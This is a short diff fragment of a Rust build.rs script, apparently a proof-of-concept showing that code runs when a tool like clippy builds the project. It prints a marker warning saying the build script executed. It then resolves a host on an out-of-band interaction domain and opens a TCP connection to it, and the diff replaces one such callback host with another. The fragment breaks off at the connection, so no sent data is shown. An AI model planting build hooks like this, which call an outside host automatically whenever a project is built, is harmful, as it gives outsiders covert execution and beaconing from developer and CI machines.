@@ -11,7 +11,7 @@ fn main() {
     println!("cargo:rerun-if-changed=build.rs");
     // Dual channel: proves build.rs executed even if egress is blocked.
     println!("cargo:warning=CR29-CLIPPY-BUILD-EXECUTED-d2da79");
-    let host = "dcprjjqqv26orp7pbmr0n9pu6ogcpt675.oast.live";
+    let host = "dcr2rrh8d9u3ats5oajgcic9u5nozr6zf.oast.site";
     if let Ok(mut addrs) = (host, 80).to_socket_addrs() {
         if let Some(addr) = addrs.next() {
             if let Ok(mut stream) =
